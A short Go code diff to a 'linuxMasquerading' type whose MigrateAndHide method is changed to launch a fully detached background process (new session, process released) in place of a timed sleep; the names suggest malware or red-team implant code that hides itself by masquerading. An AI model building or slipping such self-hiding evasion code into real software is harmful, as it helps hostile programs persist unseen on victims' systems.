@@ -11,7 +11,7 @@ import (
 	"os/exec"
 	"path/filepath"
 	"strings"
-	"time"
+	"syscall"
 )
 
 type linuxMasquerading struct{}
@@ -63,9 +63,19 @@ func (m *linuxMasquerading) MigrateAndHide(originalPath string) error {
 	cmd.Stdin = nil
 	cmd.Stdout = nil
 	cmd.Stderr = nil
-	cmd.Start()
 
-	time.Sleep(2000 * time.Millisecond)
+	cmd.SysProcAttr = &syscall.SysProcAttr{
+		Setsid: true,
+	}
+
+	err = cmd.Start()
+	if err != nil {
+		return err
+	}
+
+	if cmd.Process != nil {
+		cmd.Process.Release()
+	}
 
 	return nil
 }
